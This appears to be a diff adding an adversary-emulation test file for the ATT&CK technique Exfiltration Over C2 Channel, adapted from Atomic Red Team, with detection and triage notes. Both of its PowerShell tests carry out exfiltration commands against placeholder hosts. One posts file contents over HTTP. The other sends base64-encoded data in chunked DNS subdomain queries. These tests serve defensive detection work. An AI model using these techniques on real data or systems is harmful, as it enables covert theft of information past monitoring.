@@ -1,0 +1,121 @@
+attack_technique: T1041
+display_name: Exfiltration Over C2 Channel
+tactics:
+  - exfiltration
+description: Adversaries send stolen data out over the same channel they use for command and control (HTTP, DNS),
+  so no new connection stands out.
+defenses:
+  - Egress filtering and DNS monitoring for long or high-entropy query names.
+  - Proxy inspection of POST bodies from scripts.
+tests:
+  - id: 714376d9-8b9f-4150-a854-b2ad5473c63f
+    name: File contents posted to a web server
+    description: Writes a 100-line file and posts its contents to a web server with Invoke-WebRequest.
+    source:
+      type: art
+      art_guid: d1253f6e-c29b-49dc-b466-2147a6191932
+      art_name: C2 Data Exfiltration
+      changes: Success checks the server answered (any HTTP status; ART ignores the answer); cleanup deletes the file
+        (ART leaves it).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      destination_url:
+        description: Web server to post to.
+        type: url
+        default: https://example.com
+      filepath:
+        description: File to send.
+        type: path
+        default: $env:TEMP\simtest-LineNumbers.txt
+    execute:
+      shell: powershell
+      command: |
+        if (-not (Test-Path "#{filepath}")) { 1..100 | ForEach-Object { Add-Content -Path "#{filepath}" -Value "This is line $_." } }
+        [System.Net.ServicePointManager]::Expect100Continue = $false
+        $filecontent = Get-Content -Path "#{filepath}" -Raw
+        try { $r = Invoke-WebRequest -Uri "#{destination_url}" -Method POST -Body $filecontent -DisableKeepAlive -UseBasicParsing -ErrorAction Stop; $code = [int]$r.StatusCode }
+        catch { if ($_.Exception.Response) { $code = [int]$_.Exception.Response.StatusCode } else { Write-Error "no answer: $($_.Exception.Message)"; exit 1 } }
+        Write-Output "server answered HTTP $code"
+        exit 0
+    success_criteria: The server answers the POST.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "#{filepath}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "#{filepath}")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Scripts posting file contents to web servers, and bursts of DNS queries with long random-looking labels
+        under one domain (base64 or hex data in subdomains).
+      false_positives: Telemetry and CDNs use long labels; script-driven POSTs of local files are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1041/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1041/T1041.yaml
+
+  - id: d5b9922a-6a94-4e98-bbb5-b713970fcb56
+    name: Data sent out in DNS query names
+    description: Encodes a string and looks up each encoded chunk as a subdomain of a domain, so the data leaves in
+      DNS queries.
+    source:
+      type: art
+      art_guid: c9207f3e-213d-4cc7-ad2a-7697a7237df9
+      art_name: Text Based Data Exfiltration using DNS subdomains
+      changes: Uses URL-safe base64 without padding so each chunk is a valid DNS label (ART's standard base64 includes
+        =, + and /, and its split adds empty chunks); success checks every chunk was looked up (failed lookups are
+        expected for the default domain).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      dns_server:
+        description: Domain the data is put under.
+        type: string
+        default: dns.example.com
+      exfiltrated_data:
+        description: Data to send.
+        type: string
+        default: SecretDataToExfiltrate
+      chunk_size:
+        description: Characters per label (at most 63).
+        type: integer
+        default: '63'
+    dependencies:
+      - check: if (Get-Command Resolve-DnsName -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Resolve-DnsName is available
+    execute:
+      shell: powershell
+      command: |
+        $b64 = [Convert]::ToBase64String([System.Text.Encoding]::UTF8.GetBytes("#{exfiltrated_data}")).TrimEnd("=").Replace("+", "-").Replace("/", "_")
+        $chunks = @($b64 -split "(.{#{chunk_size}})" | Where-Object { $_ })
+        $q = 0
+        foreach ($chunk in $chunks) { Resolve-DnsName -Name ($chunk + ".#{dns_server}") -ErrorAction SilentlyContinue | Out-Null; $q++; Start-Sleep -Seconds 1 }
+        Write-Output "$q DNS queries sent for $($chunks.Count) chunks"
+        if ($q -lt 1 -or $q -ne $chunks.Count) { exit 1 }
+        exit 0
+    success_criteria: One DNS query is sent per chunk.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Scripts posting file contents to web servers, and bursts of DNS queries with long random-looking labels
+        under one domain (base64 or hex data in subdomains).
+      false_positives: Telemetry and CDNs use long labels; script-driven POSTs of local files are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1041/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1041/T1041.yaml
